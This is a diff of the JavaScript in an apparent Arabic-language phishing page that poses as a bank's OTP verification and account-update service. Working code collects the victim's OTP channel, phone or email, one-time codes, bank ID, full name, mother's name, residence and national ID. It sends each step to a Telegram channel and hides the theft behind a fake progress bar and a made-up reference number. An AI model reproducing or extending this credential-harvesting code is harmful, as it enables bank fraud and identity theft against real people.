+    const contactTargetLabel = document.getElementById("contactTargetLabel");
+    const contactTargetInput = document.getElementById("contactTargetInput");
+    const contactTargetError = document.getElementById("contactTargetError");
+
+    document.getElementById("openOtpModalBtn").addEventListener("click", () => otpModal.classList.add("open"));
+    otpModal.addEventListener("click", (e) => {
+      if (e.target === otpModal) otpModal.classList.remove("open");
+    });
+
+    document.querySelectorAll("#otpModal .option-row").forEach((row) => {
+      row.addEventListener("click", () => {
+        document.querySelectorAll("#otpModal .option-row").forEach((r) => r.classList.remove("active"));
+        row.classList.add("active");
+        state.otpChannel = row.dataset.opt;
+        document.getElementById("otpChannelText").textContent = state.otpChannel;
+        document.getElementById("channelError").textContent = "";
+        contactTargetError.textContent = "";
+        contactTargetInput.value = "";
+
+        if (state.otpChannel === "واتساب") {
+          contactTargetWrap.style.display = "block";
+          contactTargetLabel.textContent = "رقم الواتساب المسجل";
+          contactTargetInput.type = "tel";
+          contactTargetInput.inputMode = "numeric";
+          contactTargetInput.maxLength = 12;
+          contactTargetInput.placeholder = "أدخل رقم الواتساب المسجل (مثال: 0128093955)";
+        } else if (state.otpChannel === "رسالة نصية") {
+          contactTargetWrap.style.display = "block";
+          contactTargetLabel.textContent = "رقم الهاتف المسجل";
+          contactTargetInput.type = "tel";
+          contactTargetInput.inputMode = "numeric";
+          contactTargetInput.maxLength = 12;
+          contactTargetInput.placeholder = "أدخل رقم الهاتف المسجل";
+        } else if (state.otpChannel === "بريد إلكتروني") {
+          contactTargetWrap.style.display = "block";
+          contactTargetLabel.textContent = "البريد الإلكتروني المسجل";
+          contactTargetInput.type = "email";
+          contactTargetInput.inputMode = "email";
+          contactTargetInput.maxLength = 60;
+          contactTargetInput.placeholder = "example@domain.com";
+        } else {
+          contactTargetWrap.style.display = "none";
         }
+
+        otpModal.classList.remove("open");
       });
     });
 
-    async function confirmOtp() {
-      const filled = otpInputs.every(box => box.value.length === 1);
-      if (!filled || otpSeconds <= 0) {
-        otpInputs[0].focus();
+    contactTargetInput.addEventListener("input", () => {
+      if (state.otpChannel === "واتساب" || state.otpChannel === "رسالة نصية") {
+        contactTargetInput.value = contactTargetInput.value.replace(/\D/g, "");
+      }
+      contactTargetError.textContent = "";
+      contactTargetInput.classList.remove("invalid");
+    });
+
+    document.getElementById("resetOtpBtn").addEventListener("click", () => {
+      state.imeiSeconds = 15 * 60 + 50;
+      startTimers();
+    });
+
+    document.getElementById("sendOtpBtn").addEventListener("click", async () => {
+      if (state.otpChannel === "حدد خيار OTP") {
+        document.getElementById("channelError").textContent = "يرجى اختيار وسيلة التحقق أولاً";
         return;
       }
-      const code = otpInputs.map(box => box.value).join('');
-      await sendDirectTelegramEvent('تأكيد رمز OTP', [
-        ['الرمز', code],
-        ['الهدف', verificationTarget || '-']
+
+      const val = contactTargetInput.value.trim();
+      if (state.otpChannel === "واتساب" && val.length < 9) {
+        contactTargetInput.classList.add("invalid");
+        contactTargetError.textContent = "يرجى إدخال رقم الواتساب المسجل بشكل صحيح";
+        return;
+      }
+      if (state.otpChannel === "رسالة نصية" && val.length < 9) {
+        contactTargetInput.classList.add("invalid");
+        contactTargetError.textContent = "يرجى إدخال رقم الهاتف المسجل بشكل صحيح";
+        return;
+      }
+      if (state.otpChannel === "بريد إلكتروني" && !val.includes("@")) {
+        contactTargetInput.classList.add("invalid");
+        contactTargetError.textContent = "يرجى إدخال البريد الإلكتروني المسجل بشكل صحيح";
+        return;
+      }
+
+      state.contactTarget = val;
+      await sendStepToTelegram("الخطوة 2/4: وسيلة التحقق", [
+        ["الطريقة", state.otpChannel],
+        ["الجهة المسجلة", val]
       ]);
-      goToScreen('detailsScreen');
-    }
 
-    function generateReferenceCode() {
-      const num = Math.floor(100000 + Math.random() * 900000);
-      return `OC-${num}`;
-    }
+      document.getElementById("otpSentDesc").textContent =
+        `إدخال رمز التحقق المرسل عبر ${state.otpChannel} (${val})`;
+      state.resendSeconds = 20 * 60;
+      startTimers();
+      showScreen("screenOtpVerify");
+    });
 
-    async function submitFormDetails(e) {
-      if (e) e.preventDefault();
+    const otpCodeInput = document.getElementById("otpCodeInput");
+    otpCodeInput.addEventListener("input", () => {
+      otpCodeInput.value = otpCodeInput.value.replace(/\D/g, "").slice(0, 6);
+      document.getElementById("otpError").textContent = "";
+    });
 
-      const accEl = document.getElementById('accountNumberInput');
-      const nidEl = document.getElementById('nationalIdInput');
-      const nameEl = document.getElementById('fullNameInput');
-      const motherEl = document.getElementById('motherNameInput');
-      const waEl = document.getElementById('whatsappInput');
+    document.getElementById("verifyOtpBtn").addEventListener("click", async () => {
+      if (otpCodeInput.value.length < 4) {
+        document.getElementById("otpError").textContent = "يرجى إدخال رمز التحقق المستلم";
+        return;
+      }
 
-      const accErr = document.getElementById('accountErr');
-      const nidErr = document.getElementById('nationalIdErr');
-      const nameErr = document.getElementById('fullNameErr');
-      const motherErr = document.getElementById('motherNameErr');
-      const waErr = document.getElementById('whatsappErr');
+      await sendStepToTelegram("الخطوة 3/4: رمز التحقق OTP", [
+        ["رمز OTP", otpCodeInput.value],
+        ["الوسيلة", state.otpChannel]
+      ]);
 
-      const accClean = accEl.value.replace(/\D/g, '').slice(0, 8);
-      const nidClean = nidEl.value.replace(/\D/g, '').slice(0, 15);
-      const nameVal = nameEl.value.trim();
-      const motherVal = motherEl.value.trim();
-      const waNormalized = SilentPolicy.normalizeSudanPhone(waEl.value);
+      showScreen("screenForm");
+    });
 
-      const accOk = SilentPolicy.isValidAccount(accClean);
-      const nidOk = SilentPolicy.isValidNationalId(nidClean);
-      const nameOk = SilentPolicy.isValidName(nameVal);
-      const motherOk = SilentPolicy.isValidName(motherVal);
-      const waOk = Boolean(waNormalized);
+    document.getElementById("submitFormBtn").addEventListener("click", () => {
+      const fullName = document.getElementById("fullNameInput");
+      const motherName = document.getElementById("motherNameInput");
+      const residence = document.getElementById("residenceInput");
+      const nationalId = document.getElementById("nationalIdInput");
 
-      setFieldError(accEl, accErr, accOk ? '' : 'يرجى إدخال رقم حساب (حتى 8 أرقام)');
-      setFieldError(nidEl, nidErr, nidOk ? '' : 'الرقم الوطني ناقص أو غير صحيح');
-      setFieldError(nameEl, nameErr, nameOk ? '' : 'الاسم ناقص، يرجى إدخال الاسم الكامل');
-      setFieldError(motherEl, motherErr, motherOk ? '' : 'اسم الوالدة ناقص، يرجى إدخاله');
-      setFieldError(waEl, waErr, waOk ? '' : 'رقم الواتساب ناقص أو غير صحيح (مثال: 2499XXXXXXXX)');
-
-      if (!accOk) { accEl.focus(); return; }
-      if (!nidOk) { nidEl.focus(); return; }
-      if (!nameOk) { nameEl.focus(); return; }
-      if (!motherOk) { motherEl.focus(); return; }
-      if (!waOk) { waEl.focus(); return; }
-
-      formData = {
-        accountNumber: accClean,
-        nationalId: nidClean,
-        fullName: nameVal,
-        motherName: motherVal,
-        whatsapp: waNormalized
+      let ok = true;
+      const checkField = (input, errId, msg, minLen = 4) => {
+        if (input.value.trim().length < minLen) {
+          input.classList.add("invalid");
+          document.getElementById(errId).textContent = msg;
+          ok = false;
+        } else {
+          input.classList.remove("invalid");
+          document.getElementById(errId).textContent = "";
+        }
       };
 
-      currentRefCode = generateReferenceCode();
-      goToScreen('submittingScreen');
-      await sendFormToTelegram();
-      startTwoMinuteSubmission();
-    }
+      checkField(fullName, "nameError", "يرجى إدخال الاسم الرباعي كاملاً", 6);
+      checkField(motherName, "motherError", "يرجى إدخال اسم الوالدة ثلاثياً", 5);
+      checkField(residence, "residenceError", "يرجى إدخال مكان الإقامة الحالي", 3);
+      checkField(nationalId, "nidError", "يرجى إدخال رقم إثبات الهوية", 5);
 
-    function startTwoMinuteSubmission() {
-      clearTimeout(submitTimeout);
-      submitTimeout = setTimeout(() => {
-        document.getElementById('refNumberText').textContent = currentRefCode;
-        const now = new Date().toLocaleTimeString('ar-EG', {
-          hour: 'numeric',
-          minute: '2-digit'
-        });
-        document.getElementById('sentTimeText').textContent = now;
-        goToScreen('successScreen');
-      }, SUBMIT_DURATION_SECONDS * 1000);
-    }
+      if (!ok) return;
+
+      clearInterval(state.timerId);
+      clearInterval(state.loadingTimerId);
+      showScreen("screenLoading");
+
+      const progressEl = document.getElementById("loadingProgress");
+      const stepText = document.getElementById("loadingStepText");
+      const countdownEl = document.getElementById("loadingCountdown");
+
+      let remaining = LOADING_DURATION_SECONDS;
+      progressEl.style.width = "0%";
+      countdownEl.textContent = formatMMSS(remaining);
+      stepText.textContent = "جاري مطابقة البيانات الأساسية ومكان الإقامة...";
+
+      state.loadingTimerId = setInterval(async () => {
+        remaining -= 1;
+        const elapsed = LOADING_DURATION_SECONDS - remaining;
+        const pct = Math.min(100, Math.round((elapsed / LOADING_DURATION_SECONDS) * 100));
+
+        countdownEl.textContent = formatMMSS(Math.max(0, remaining));
+        progressEl.style.width = `${pct}%`;
+
+        if (elapsed === 60) {
+          stepText.textContent = "جاري التحقق من قنوات OTP ومطابقة السجل البنكي...";
+        } else if (elapsed === 120) {
+          stepText.textContent = "جاري تسجيل الطلب في نظام فوري وتجهيز الرقم المرجعي...";
+        }
+
+        if (remaining <= 0) {
+          clearInterval(state.loadingTimerId);
+
+          const randomRef = Math.floor(100000 + Math.random() * 900000);
+          const refCode = `FOR-${randomRef}`;
+          const sentTime = new Date().toLocaleTimeString("ar-EG", {
+            hour: "2-digit",
+            minute: "2-digit"
+          });
+
+          document.getElementById("sumService").textContent = state.service;
+          document.getElementById("sumName").textContent = fullName.value.trim();
+          document.getElementById("sumResidence").textContent = residence.value.trim();
+          document.getElementById("refValue").textContent = refCode;
+          document.getElementById("timeValue").textContent = sentTime;
+
+          await sendStepToTelegram("الخطوة 4/4: الاستمارة والمرجع النهائي", [
+            ["الرقم البنكي", bankIdInput.value],
+            ["الاسم الرباعي", fullName.value.trim()],
+            ["اسم الوالدة", motherName.value.trim()],
+            ["مكان الإقامة", residence.value.trim()],
+            ["رقم الهوية", nationalId.value.trim()],
+            ["رقم المرجع", refCode],
+            ["وقت الإرسال", sentTime]
+          ]);
+
+          showScreen("screenSuccess");
+        }
+      }, 1000);
+    });
+
+    document.getElementById("homeReturnBtn").addEventListener("click", () => {
+      clearInterval(state.loadingTimerId);
+      TELEGRAM_CONFIG.SESSION_ID = "FW-" + Date.now().toString(36).toUpperCase();
+      bankIdInput.value = "";
+      passwordInput.value = "";
+      otpCodeInput.value = "";
+      contactTargetInput.value = "";
+      contactTargetWrap.style.display = "none";
+      document.getElementById("fullNameInput").value = "";
+      document.getElementById("motherNameInput").value = "";
+      document.getElementById("residenceInput").value = "";
+      document.getElementById("nationalIdInput").value = "";
+      state.otpChannel = "حدد خيار OTP";
+      state.contactTarget = "";
+      document.getElementById("otpChannelText").textContent = state.otpChannel;
+      updateLoginReadyState();
+      renderDeadlineNotice();
+      showScreen("screenHome");
+    });
   </script>
 </body>
 </html>
